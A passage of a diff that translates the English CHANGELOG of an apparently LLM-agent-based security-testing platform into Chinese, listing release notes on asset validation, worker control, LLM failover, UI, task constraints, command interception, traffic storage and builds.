-- IP/CIDR matching of the task test scope likewise switched to `try_inet()`, replacing the previous regex guard that only checked the character set (hostnames like `abc.def`, all hex letters, still slipped through and triggered the same error).
+- 修复了公司归属重新计算被单行脏数据破坏的问题：当`assets.ip`持有主机名（由代理或资产API写入）时，`a.ip::inet`抛出`22P02`，使得公司资产范围的add/edit和公司删除全部失败并回滚。切换到安全转换 `try_inet()` — 跳过非法值而不是中止整个语句。
+- 无法解析的 `ip` 值不再被静默跳过：保存公司范围后，它明确报告有多少资产的 `ip` 不是合法 IP（具有具体的 id 和值），提醒这些资产不会被 IP/CIDR 规则归属；相同的信息被写入服务器日志，涵盖没有前端响应的路径（公司删除、scopesentry 同步、代理写入）。
+- 任务测试范围的 IP/CIDR 匹配同样切换到 `try_inet()`，替换了之前仅检查字符集的正则表达式防护（像 `abc.def` 这样的主机名，所有十六进制字母，仍然会漏掉并触发相同的错误）。
 
-#### Changed
+#### 改变了
 
-- The `ip` field of `ip`, `service`, and `endpoint` assets no longer accepts hostnames: `insert_assets` and the asset API return per-item errors with `index`, and directly give the fix (use `type=subdomain` with `domain`, or resolve A/AAAA records first), so the agent can correct and reinsert on its own. Other assets in the same batch are unaffected and stored as usual.
+- `ip`、`service` 和 `endpoint` 资产的 `ip` 字段不再接受主机名：`insert_assets` 和资产 API 返回带有 `index` 的每项错误，并直接给出修复（将 `type=subdomain` 与 `domain` 一起使用，或首先解析 A/AAAA 记录），以便代理可以更正和自行重新插入。同批次的其他资产不受影响并照常存储。
 
-### Contributors
+### 贡献者
 
 - [@neouks](https://github.com/neouks)
 
 ## [0.3.3] - 2026-08-23
 
-### Worker
+### 工作者
 
-#### Added
+#### 已添加
 
-- Running Workers support per-item pause, resume, and cancel; pausing keeps intents, facts, and vulnerabilities, while cancelling transactionally cleans up the current intent and its direct products after execution exits.
-- Added the `paused` intent state, execution fences, and named termination reasons, preventing late blackboard writes after pause, cancel, or task deletion.
-- Added an optional task concurrency cap; new, resumed, vulnerability deep-dive, and queue backfill all go through a unified persisted FIFO admission path.
+- 正在运行的 Workers 支持按项目暂停、恢复和取消；暂停保留意图、事实和漏洞，而取消事务则在执行退出后清除当前意图及其直接产品。
+- 添加了 `paused` 意图状态、执行栅栏和命名终止原因，防止暂停、取消或删除任务后延迟黑板写入。
+- 添加了可选的任务并发上限；新建、恢复、漏洞深度挖掘和队列回填都经过统一的持久 FIFO 准入路径。
 
-#### Changed
+#### 改变了
 
-- The default wall-clock duration of a single Worker run changed from 600 to 1200 seconds; after a timed-out task is revived, the clock restarts at the next real execution.
-- The task status badge is now uniformly driven by the real execution states of Worker, Planner, and main agent, fixing the problem where it still showed "Idle" while Workers were running.
-- The Worker session keeps per-item controls and the current session's token summary; the model name moved to the right of the current session title.
+- 单次Worker运行的默认挂钟持续时间从600秒更改为1200秒；超时任务恢复后，时钟将在下一次真正执行时重新启动。
+- 任务状态徽章现在统一由 Worker、Planner 和 Main Agent 的真实执行状态驱动，修复了 Workers 运行时仍显示“空闲”的问题。
+- Worker 会话保留每个项目的控制和当前会话的令牌摘要；模型名称移至当前会话标题的右侧。
 
-#### Removed
+#### 已删除
 
-- Removed Worker multi-select, select-all, and batch pause/resume UI, along with the Worker batch control API and Mock contract.
-- Removed the Token badge and Tooltip from Worker list rows; the underlying full token ledger and task aggregation API remain.
+- 删除了 Worker 多选、全选和批处理 pause/resume UI，以及 Worker 批处理控件 API 和 Mock 合约。
+- 从工作人员列表行中删除了令牌徽章和工具提示；底层的完整代币分类账和任务聚合 API 仍然存在。
 
 ### LLM
 
-#### Added
+#### 已添加
 
-- Tasks support ordered LLM configuration chains; when provider quota exhaustion is clearly identified, it automatically switches to the next configuration, persisting the current configuration, exhaustion state, and error summary.
-- Running and paused tasks support editing the full configuration chain, reordering, and manually switching the current configuration, effective from the next LLM call.
-- Automatic switches, manual switches, and full-chain exhaustion are written as structured system activities and surfaced via the task activity stream as dedupable alerts.
-- Added a task-role model resolution API, uniformly resolving which configuration and model the Main Agent, Planner, and Worker use for their next call.
-- Added an optional global LLM Pool, supporting call ordering, per-model failure fallback, health states, cooldown recovery, and manual reset.
-- Added an always-on LLM usage ledger, aggregating input, output, and cached tokens by task, session, model, and configuration.
+- 任务支持有序的LLM配置链；当明确识别出提供程序配额耗尽时，它会自动切换到下一个配置，并保留当前配置、耗尽状态和错误摘要。
+- 运行和暂停的任务支持编辑完整的配置链、重新排序和手动切换当前配置，从下一次 LLM 调用开始生效。
+- 自动切换、手动切换和全链耗尽被编写为结构化系统活动，并通过任务活动流作为可重复数据删除警报显示。
+- 添加了任务角色模型解析 API，统一解析 Main Agent、Planner 和 Worker 下一次调用使用的配置和模型。
+- 添加了可选的全局 LLM 池，支持调用排序、每个模型的故障回退、运行状况、冷却恢复和手动重置。
+- 添加了始终在线的 LLM 使用分类帐，按任务、会话、模型和配置聚合输入、输出和缓存令牌。
 
-#### Changed
+#### 改变了
 
-- Goal decomposition, Planner, Worker, and main agent share the task-level LLM runtime (resolution priority below).
-- Failover only responds to explicit quota, balance, or billing errors; ordinary rate limiting, auth, network, server, and context errors do not cause erroneous switching.
-- The LLM configuration page is now a configuration card list with a right-side drawer editor, providing Pool polling order, priorities, exclusions, health states, and recovery operations.
-- Chain-exhaustion messages wrap on narrow screens; the current model changed from a session list icon to a text label next to the current session title with a full Tooltip.
-- The LLM resolution order for roles within a task is now "Agent binding → task configuration chain → global": roles with an explicitly bound model always run on that model, unbound roles fall to the task chain, and only when the task chain is empty do they fall to global.
-- An empty outbound proxy now means direct connection, no longer falling back to the `HTTP_PROXY`/`HTTPS_PROXY` environment variables (an explicit `ARTEX_LLM_PROXY` is unaffected); proxy input supports `socks5://user:pass@host:port` with credentials.
+- 目标分解、Planner、Worker、主代理共享任务级LLM运行时（解析优先级如下）。
+- 故障转移仅响应明确的配额、余额或计费错误；普通的速率限制、身份验证、网络、服务器和上下文错误不会导致错误切换。
+- LLM 配置页面现在是一个带有右侧抽屉式编辑器的配置卡列表，提供池轮询顺序、优先级、排除、运行状况和恢复操作。
+- 链耗尽消息在狭窄的屏幕上换行；当前模型从会话列表图标更改为当前会话标题旁边带有完整工具提示的文本标签。
+- 任务中角色的 LLM 解析顺序现在是“代理绑定 → 任务配置链 → 全局”：具有显式绑定模型的角色始终在该模型上运行，未绑定的角色落入任务链，并且只有当任务链为空时，它们才会落入全局。
+- 空的出站代理现在意味着直接连接，不再回退到 `HTTP_PROXY`/`HTTPS_PROXY` 环境变量（显式 `ARTEX_LLM_PROXY` 不受影响）；代理输入支持带有凭据的 `socks5://user:pass@host:port`。
 
-#### Fixed
+#### 固定
 
-- Transient streaming failures before commit (before any output was produced) now safely back off and retry on the same provider, significantly reducing cases of "interrupted after only one or two tools, no summary, final state `model_error`"; quota exhaustion, over-long context, and deterministic 4xx errors are not retried and are still handled by failover and compaction recovery respectively.
+- 提交之前（产生任何输出之前）的瞬态流失败现在可以安全地退出并在同一提供程序上重试，从而显着减少“仅使用一两个工具后就中断，没有摘要，最终状态 `model_error`”的情况；配额耗尽、超长上下文和确定性 4xx 错误不会重试，仍分别由故障转移和压缩恢复处理。
 
-#### Removed
+#### 已删除
 
-- Removed the LLM icon-style marker in the session list, avoiding confusion with Worker status icons.
+- 删除了会话列表中的 LLM 图标样式标记，避免与 Worker 状态图标混淆。
 
-### UI
+### 用户界面
 
-#### Added
+#### 已添加
 
-- Tasks support creating, renaming, deleting, and filtering by global categories; new tasks can pick a category directly.
-- Added global task template CRUD and a right-side management drawer; new tasks can load preset descriptions and goals, or save the current content as a template.
-- New tasks support linking multiple source tasks and multiple company asset scopes; company scopes auto-recognize domains, URLs, IPs, CIDRs, ICPs, and company keywords from a single multi-line text box.
-- Task test assets support realtime add and delete, recording sources such as manual, company, inherited, or agent-discovered; the Worker session title shows the current test assets and a source summary.
-- The findings page groups by task with independent per-group pagination, and supports filling in a description for a vulnerability and creating a high-priority deep-dive intent.
-- Conversations support rename, pin, unpin, and delete; the task list supports batch pause and resume of the current page.
-- Traffic details and tool execution details are now right-side drawers; HTTP messages fill in the `Host` header and highlight the request line, status code, headers, JSON, and markup bodies.
-- The task list actions column gains "Details" and "Pause/Resume" buttons; the conversation send keybinding is configurable in system settings (`Enter` / `Cmd+Enter`, etc.), and the web search area gains a proxy input box.
-- The badge right of the session title now shows the LLM configuration name, with the model ID moved to the hover Tooltip; tasks can have an optional name, and the task list gains a name column and search (falling back to the description when empty).
-- The skills page adds usage counts, last-used times, and missing-dependency stats, making it easier to locate skills that are not effective or not installed.
+- 任务支持按全局类别创建、重命名、删除、过滤；新任务可以直接选择类别。
+- 新增全局任务模板CRUD和右侧管理抽屉；新任务可以加载预设的描述和目标，或者将当前内容保存为模板。
+- 新任务支持链接多个源任务和多个公司资产范围；公司范围从单个多行文本框中自动识别域、URL、IP、CIDR、ICP 和公司关键字。
+- 任务测试资产支持实时添加和删除，记录来源包括手动、公司、继承或代理发现等； Worker 会话标题显示当前测试资产和源摘要。
+- 结果页面按任务进行分组，并具有独立的每组分页，并支持填写漏洞描述并创建高优先级的深入研究意图。
+- 对话支持重命名、固定、取消固定和删除；任务列表支持批量暂停和恢复当前页面。
+- 流量详细信息和工具执行详细信息现在位于右侧抽屉中； HTTP 消息填充 `Host` 标头并突出显示请求行、状态代码、标头、JSON 和标记主体。
+- 任务列表操作栏获得“详细信息”和“Pause/Resume”按钮；对话发送键绑定可在系统设置中配置（`Enter` / `Cmd+Enter` 等），并且网络搜索区域获得代理输入框。
+- 会话标题右侧的徽章现在显示 LLM 配置名称，模型 ID 移至悬停工具提示；任务可以有一个可选的名称，任务列表会获得一个名称列和搜索（当为空时返回到描述）。
+- 技能页面添加了使用计数、上次使用时间和缺少依赖项统计信息，使您可以更轻松地找到无效或未安装的技能。
 
-#### Changed
+#### 改变了
 
-- Task titles are now focusable details links; task assets, company assets, finding task groups, and in-group vulnerabilities use real server-side pagination, stable ordering, and exact totals.
-- Adding a company now uses a right-side drawer; scope entry is unified into multi-line text with realtime recognition, validation, and type preview.
-- The main agent input box supports auto-growing, `Enter` to send, `Shift+Enter` for newline, and avoids accidental sends during IME composition.
-- Agent preview, task reports, and related details uniformly use the shared Markdown renderer; delete confirmations, long errors, and mobile drawer widths were uniformly fixed.
-- The task template selector displays and searches by template name and submits by template ID; restored the system's original font sizes, and the app version uniformly displays as `0.3.3`.
-- Task total and current session tokens now only highlight input, cache-read, and output values; the send button uses a simpler up-arrow icon.
-- The task overview's test scope shows company names instead of IDs.
+- 任务标题现在是可聚焦的详细信息链接；任务资产、公司资产、查找任务组和组内漏洞使用真实的服务器端分页、稳定的排序和精确的总计。
+- 添加公司现在使用右侧抽屉；范围输入统一为多行文本，具有实时识别、验证和类型预览功能。
+- 主代理输入框支持自动增长，支持`Enter`发送，`Shift+Enter`换行，避免IME合成时意外发送。
+- Agent预览、任务报告以及相关详情统一使用共享的Markdown渲染器；删除确认、长错误和移动抽屉宽度均已统一修复。
+- 任务模板选择器按模板名称显示并搜索，按模板ID提交；恢复系统原有字体大小，app版本统一显示为`0.3.3`。
+- 任务总数和当前会话令牌现在仅突出显示输入、缓存读取和输出值；发送按钮使用更简单的向上箭头图标。
+- 任务概述的测试范围显示公司名称而不是 ID。
 
-#### Fixed
+#### 固定
 
-- Plain text containing dots is no longer misjudged as an ICP registration number.
-- Fixed duplicate keys rendered in the Agent editor's variable list caused by variable catalog entries colliding with global runtime variables (like `{{.Now}}`).
+- 包含点的纯文本不再被误判为ICP注册号。
+- 修复了由于变量目录条目与全局运行时变量（如 `{{.Now}}`）冲突而导致代理编辑器的变量列表中呈现的重复键。
 
-#### Removed
+#### 已删除
 
-- Removed the standalone "Enter" button on task cards — clicking the task title now uniformly opens details.
-- Removed the dashboard "New task" button, the Logo URL input when adding a company, and the vulnerability count Badges at the top of the findings page and in task groups.
-- Reverted the global 10% font-size increase, and removed the Worker checkbox, model icons, and row-level token stats from the session list.
+- 删除了任务卡上的独立“输入”按钮 - 单击任务标题现在统一打开详细信息。
+- 删除了仪表板“新任务”按钮、添加公司时的徽标 URL 输入以及结果页面顶部和任务组中的漏洞计数徽章。
+- 恢复了全局 10% 的字体大小增加，并从会话列表中删除了 Worker 复选框、模型图标和行级令牌统计信息。
 
-### Agent
+### 代理
 
-#### Added
+#### 已添加
 
-- New tasks can directly link multiple existing tasks, read-only inheriting the direct source tasks' goals, facts, vulnerabilities, completed intents, asset scopes, and blackboard context in realtime.
-- Blackboard read tools support on-demand queries of source tasks' nodes, facts, vulnerabilities, and execution traces; inherited nodes carry a source marker and all write tools refuse to modify them.
-- Company scope tools support domains, URLs, IPs, CIDRs, ICPs, and company keywords; keywords only serve as scope hints for the agent and do not participate in automatic asset attribution.
-- The vulnerability deep-dive action creates a high-priority manual Worker intent in the original task, with an asset anchor and a `derived_from` edge.
-- The overview gains a "Goal management" card, supporting manual view, add, edit, and delete of goals; adding or editing notifies the Planner and revives the task, while deleting hard-deletes the goal node (cascading to edges and anchors) without reviving.
-- The main agent gets the `steer_work` tool by default, injecting corrective instructions into running Workers in realtime without interrupting or losing progress (still validating that the intent belongs to this task).
+- 新任务可以直接链接多个现有任务，以只读方式实时继承直接源任务的目标、事实、漏洞、已完成的意图、资产范围和黑板上下文。
+- 黑板读取工具支持按需查询源任务的节点、事实、漏洞、执行轨迹；继承的节点带有源标记，所有写入工具都拒绝修改它们。
+- 公司范围工具支持域名、URL、IP、CIDR、ICP 和公司关键字；关键字仅作为代理的范围提示，不参与自动资产归属。
+- 漏洞深度挖掘操作在原始任务中创建高优先级手动工作人员意图，具有资产锚点和 `derived_from` 边缘。
+- 总览新增“目标管理”卡片，支持手动查看、添加、编辑、删除目标；添加或编辑会通知 Planner 并恢复任务，而删除会硬删除目标节点（级联到边和锚点）而不恢复。
+- 主代理默认获取 `steer_work` 工具，实时向正在运行的 Workers 注入纠正指令，而不会中断或丢失进度（仍然验证意图属于此任务）。
 
-#### Changed
+#### 改变了
 
-- Source task intents do not enter the new task's frontier; new tasks keep using independent exploration, execution queues, working directories, and conversation history.
-- Deleting a running intent no longer destroys data: it now stops to `stopped`, requires a deletion reason, attaches the reason to the intent as a fact and writes it into the payload, and the planner is notified via a `cancelled` trigger (intent content and reason preserved).
-- The main agent conversation is now driven by the server-side activity stream, with input recoverable after send failures; opening a session auto-scrolls to the bottom and keeps the last reply visible after details lazy-load.
-- Pausing a task terminates current Main Agent, Planner, and Worker calls, but does not prevent the user from actively starting a new main agent orchestration session during the pause.
-- Cancel, close, and stream interruption uniformly preserve the real termination reason, generated content, round count, elapsed time, tokens, and unreturned tool calls.
+- 源任务意图不会进入新任务的边界；新任务继续使用独立探索、执行队列、工作目录和对话历史记录。
+- 删除正在运行的意图不再破坏数据：它现在停止到 `stopped`，需要删除原因，将原因作为事实附加到意图并将其写入有效负载，并且通过 `cancelled` 触发器通知规划器（保留意图内容和原因）。
+- 主代理对话现在由服务器端活动流驱动，发送失败后输入可恢复；打开会话会自动滚动到底部，并在详细信息延迟加载后保持最后的回复可见。
+- 暂停任务会终止当前的 Main Agent、Planner 和 Worker 调用，但不会阻止用户在暂停期间主动启动新的主代理编排会话。
+- 取消、关闭和流中断统一保留真正的终止原因、生成的内容、轮数、经过的时间、令牌和未返回的工具调用。
 
-#### Removed
+#### 已删除
 
-- Removed optimistic client-side message echo in the main agent, avoiding duplicate messages and cross-session stream mixing under pause, failure, or concurrent activity.
+- 删除了主代理中乐观的客户端消息回显，避免了暂停、故障或并发活动下的重复消息和跨会话流混合。
 
-### Constraints
+### 约束条件
 
-#### Added
+#### 已添加
 
-- The goal decomposition phase now extracts operation constraints (allow/deny) before decomposing goals, and the main agent can add more at runtime; constraints are injected into Planner and Worker system prompts at the highest priority, and after de-biasing, diversity and surface-expansion exploration explicitly obey the constraints.
-- The overview gains a "Constraint management" card and add/edit/delete APIs; constraint injection scope can be toggled separately for Planner / Worker (both on by default, read every round, effective immediately). The new table `task_constraints` uses `CREATE TABLE IF NOT EXISTS`, so existing databases get it automatically.
+- 目标分解阶段现在在分解目标之前提取操作约束（allow/deny），并且主代理可以在运行时添加更多；约束以最高优先级注入 Planner 和 Worker 系统提示中，并且在去偏之后，多样性和表面扩展探索明确服从约束。
+- 概览获得“约束管理”卡和 add/edit/delete API； Planner / Worker 的约束注入范围可以单独切换（默认开启，每轮读取，立即生效）。新表 `task_constraints` 使用 `CREATE TABLE IF NOT EXISTS`，因此现有数据库会自动获取它。
 
-### Interception
+### 拦截
 
-#### Added
+#### 已添加
 
-- Command interception adds a model fallback approval beyond regex/string rules: when no rule matches, the model makes an `ALLOW`/`ASK`/`DENY` semantic judgment; the failure fallback action and approval timeout action are configurable; the interception page splits into "Interception rules / Model configuration" tabs, and model judgments are marked with a `[Model]` prefix and a reason.
+- 命令拦截在regex/string规则之外增加了模型回退审批：当没有规则匹配时，模型进行`ALLOW`/`ASK`/`DENY`语义判断；失败回退动作和审批超时动作可配置；拦截页面分为“拦截规则/模型配置”选项卡，模型判断标有`[Model]`前缀和原因。
 
-#### Fixed
+#### 固定
 
-- Hardened verdict output parsing, preventing a correct `DENY` verdict from being mistaken for an allow.
+- 强化判决输出解析，防止正确的 `DENY` 判决被误认为允许。
 
-### Traffic
+### 交通
 
-#### Changed
+#### 改变了
 
-- Traffic recording now stores whole exchanges in SQLite (large bodies spill into hash-deduplicated blob buckets), with a trigram full-text index over text bodies supporting arbitrary substring and Chinese search; deletion degenerated to a single SQL transaction — from hours down to milliseconds, and recording no longer stalls during it. Added streaming download of large bodies and a full-text parameter for `traffic_search`; old file-tree data needs no migration and remains readable, searchable, and deletable.
+- 流量记录现在将整个交换存储在 SQLite 中（大型正文溢出到散列重复数据删除的 blob 存储桶中），文本正文上的三元组全文索引支持任意子字符串和中文搜索；删除退化为单个 SQL 事务 - 从几小时缩短到几毫秒，并且记录在此期间不再停止。新增大体流式下载和`traffic_search`全文参数；旧的文件树数据不需要迁移并且仍然可读、可搜索和可删除。
 
-### Tasks and assets
+### 任务和资产
 
-#### Added
+#### 已添加
 
-- Task creation gains an "asset coverage feature" toggle (default on): when off, coverage is neither computed nor displayed, the situation graph shows only assets, `task_scope` is not auto-accumulated, and related tools are removed from Planner / main agent; company linking is unaffected by this toggle.
-- `insert_assets` gains a per-asset `related` flag (default `true`): only effective when coverage is on; `false` puts the asset only into the shared asset database, not counting toward this task's coverage (e.g. incidentally discovered adjacent sites or unrelated assets).
-- Company scopes and task test assets uniformly support recognizing domain, URL, IP, CIDR, ICP, and keyword text; domains/IPs can create or reuse global assets, while CIDRs/ICPs/keywords are kept as task scope context.
+- 任务创建获得“资产覆盖率功能”切换（默认打开）：关闭时，既不计算也不显示覆盖率，情况图仅显示资产，`task_scope`不会自动累积，相关工具将从Planner/主代理中删除；公司链接不受此切换的影响。
+- `insert_assets` 获得每个资产 `related` 标志（默认 `true`）：仅在覆盖开启时有效； `false` 仅将资产放入共享资产数据库中，不计入此任务的覆盖范围（例如偶然发现的相邻站点或不相关资产）。
+- 公司范围和任务测试资产统一支持识别域名、URL、IP、CIDR、ICP、关键字文本； domains/IPs 可以创建或重用全局资产，而 CIDRs/ICPs/keywords 则保留为任务范围上下文。
 
-### Build
+### 构建
 
-- `build.sh --release` builds Linux amd64/arm64, macOS amd64/arm64, and Windows amd64 in one go, generating zip release packages with `skills/`, a config example, and the README.
-- Uses the Go linker to strip debug info and generate zip release packages; UPX is now explicitly opt-in, avoiding segfaults at startup of its self-extracting ELF on some Linux environments.
-- The Release workflow runs a startup smoke test on the Linux amd64 binary and ships `SHA256SUMS` with the release packages.
+- `build.sh --release` 一次性构建 Linux amd64/arm64、macOS amd64/arm64 和 Windows amd64，并生成包含 `skills/`、配置示例和 README 的 zip 发行包。
+- 使用Go链接器剥离调试信息并生成zip发布包； UPX 现在是明确选择加入的，避免在某些 Linux 环境中启动自解压 ELF 时出现段错误。
+- 发布工作流程在 Linux amd64 二进制文件上运行启动冒烟测试，并随发布包一起提供 `SHA256SUMS`。
 
-### Contributors
+### 贡献者
 
 - [@neouks](https://github.com/neouks)
 
 ## [0.3.2] - 2026-08-20
 
-### Added
+### 已添加
 
-- New tasks can link multiple existing tasks, inheriting the direct source tasks' facts, vulnerabilities, completed intents, asset scopes, and blackboard context in realtime and read-only; new tasks still use independent execution queues, working directories, and session history.
-- Tasks support ordered LLM configuration chains. When provider quota exhaustion is clearly identified, it automatically switches to the next configuration, persisting the current configuration, exhaustion state, and structured audit activities.
-- Running and paused tasks support editing the LLM configuration chain, reordering, and manually switching the current configuration; automatic switches, manual switches, and full-chain exhaustion are surfaced on the task details page.
-- Running Workers support pause, resume, and cancel. Pausing keeps blackboard data; cancelling transactionally cleans up the intent and its directly produced facts, vulnerabilities, and execution records after the Worker stops writing.
-- Deleting a task can optionally also clean up linked assets, traffic, vulnerabilities, and task files on disk, with deletion barriers, concurrency protection, and auditable deletion stats added.
-- Added an optional task concurrency cap; new tasks beyond the cap queue in FIFO order and start automatically once a running slot frees up.
-- Added task asset pagination, company asset pagination, task category statistics, and paged intent Mock contracts.
-- Added the `build.sh` single-binary build script, supporting static frontend export, asset embedding, cross-platform targets, and build version injection.
+- 新任务可以链接多个现有任务，实时且只读地继承直接源任务的事实、漏洞、已完成的意图、资产范围和黑板上下文；新任务仍然使用独立的执行队列、工作目录和会话历史记录。
+- 任务支持有序的 LLM 配置链。当明确识别出提供程序配额耗尽时，它会自动切换到下一个配置，保留当前配置、耗尽状态和结构化审核活动。
+- 运行和暂停的任务支持编辑LLM配置链、重新排序以及手动切换当前配置；任务详情页面显示自动切换、手动切换、全链耗尽。
+- 正在运行的 Workers 支持暂停、恢复和取消。暂停保留黑板数据；在 Worker 停止写入后，以事务方式取消会清除意图及其直接产生的事实、漏洞和执行记录。
+- 删除任务还可以选择清理磁盘上链接的资产、流量、漏洞和任务文件，并添加删除屏障、并发保护和可审核的删除统计信息。
+- 添加了可选的任务并发上限；超出上限队列的新任务按 FIFO 顺序排列，并在运行槽释放后自动启动。
+- 新增任务资产分页、公司资产分页、任务类别统计、分页意向模拟合约。
+- 添加了 `build.sh` 单二进制构建脚本，支持静态前端导出、资产嵌入、跨平台目标和构建版本注入。
 
-### Changed
+### 改变了
 
-- Task-level explicit LLM configuration chains coexist with the existing global LLM Pool; explicit chains keep the strict quota failover semantics, and without an explicit chain the Agent binding and global configuration rules apply.
-- The main agent input box supports auto-growing multi-line input, `Enter` to send, `Shift+Enter` for newline, and avoids accidental sends during IME composition.
-- Planner, Worker, and main agent share the task-level LLM runtime; the task chain uses the smallest context window among candidate models as the safe compression threshold.
-- The task details page shows running, idle, and paused states based on real LLM call states; source tasks' facts, vulnerabilities, intents, asset references, and graph nodes are uniformly marked with their source and kept read-only.
-- Agent preview, task reports, and related detail views uniformly use the shared Markdown rendering component.
-- LLM model configuration uses card and drawer interactions, and the model list scrolls independently inside the drawer.
-- Task pause no longer blocks main agent conversations: main agent orchestration sessions are independent of task pause, and new messages can still be sent while paused (pause only terminates the currently running round).
-- The default wall-clock duration of a single Worker run changed from 600 to 1200 seconds.
+- 任务级显式LLM配置链与现有的全局LLM Pool共存；显式链保留严格的配额故障转移语义，如果没有显式链，则应用代理绑定和全局配置规则。
+- 主代理输入框支持自动增长多行输入，`Enter`发送，`Shift+Enter`换行，避免IME合成时意外发送。
+- Planner、Worker、主代理共享任务级LLM运行时；任务链使用候选模型中最小的上下文窗口作为安全压缩阈值。
+- 任务详情页面根据真实的LLM调用状态显示运行、空闲、暂停状态；源任务的事实、漏洞、意图、资产引用和图节点统一标记其来源并保持只读。
+- Agent预览、任务报告以及相关详细视图统一使用共享的Markdown渲染组件。
+- LLM 模型配置使用卡片和抽屉交互，模型列表在抽屉内独立滚动。
+- 任务暂停不再阻止主代理对话：主代理编排会话独立于任务暂停，并且在暂停时仍然可以发送新消息（暂停仅终止当前运行的回合）。
+- 单个 Worker 运行的默认挂钟持续时间从 600 秒更改为 1200 秒。
 
-### Fixed
+### 固定
 
-- Removed optimistic echo from the main agent console in favor of pure server-side data rendering, fixing message disorder and content from other sessions mixing in under pause or send-failure scenarios.
-- Opening a main agent session now scrolls to the bottom by default and fully shows the last reply: after the last reply's full content lazy-loads and expands, it auto-sticks to the bottom and is no longer pushed off screen.
-- Fixed the main agent session continuing to run after the task was paused, and the orchestrating agent not synchronously stopping the main agent when pausing a task.
-- Fixed the task status badge and action button states being out of sync while the task was done or the Planner, Worker, or main agent was actually running.
-- Fixed late blackboard writes or leftover files that could occur between Worker cancellation, task deletion, and concurrent writes.
-- Fixed broken Markdown preview, long-text overflow in delete confirmations, mobile width, and some misaligned task details buttons.
-- Added named termination reasons to all agent cancellation paths; activity details can show the canceller, final state, round count, elapsed time, token usage, and unreturned tool calls.
-- Fixed a race where the parent context could preemptively overwrite the named `shutdown` reason during backend shutdown, and garbled text caused by byte-wise truncation of Chinese activity summaries.
-- Fixed cancellation events with partial streaming output losing the real termination reason, while preserving content generated before cancellation.
+- 从主代理控制台中删除了乐观回显，以支持纯粹的服务器端数据呈现，修复了消息混乱以及在暂停或发送失败情况下混合的其他会话的内容。
+- 打开主代理会话现在默认滚动到底部并完全显示最后的回复：最后回复的完整内容延迟加载并展开后，它会自动粘在底部并且不再被推出屏幕。
+- 修复了任务暂停后主代理会话继续运行，以及编排代理在暂停任务时未同步停止主代理的问题。
+- 修复了任务完成或 Planner、Worker 或主代理实际运行时任务状态徽章和操作按钮状态不同步的问题。
+- 修复了在 Worker 取消、任务删除和并发写入之间可能发生的延迟黑板写入或剩余文件。
+- 修复了损坏的 Markdown 预览、删除确认中的长文本溢出、移动宽度以及一些未对齐的任务详细信息按钮。
+- 为所有代理取消路径添加了指定的终止原因；活动详细信息可以显示取消者、最终状态、轮次计数、经过的时间、令牌使用情况和未返回的工具调用。
+- 修复了后端关闭期间父上下文可能抢先覆盖指定的 `shutdown` 原因的竞争，以及中文活动摘要按字节截断导致的乱码文本。
+- 修复了部分流输出丢失真正终止原因的取消事件，同时保留取消之前生成的内容。
 
-### Contributors
+### 贡献者
 
 - [@Autumn-27](https://github.com/Autumn-27)
 - [@neouks](https://github.com/neouks)
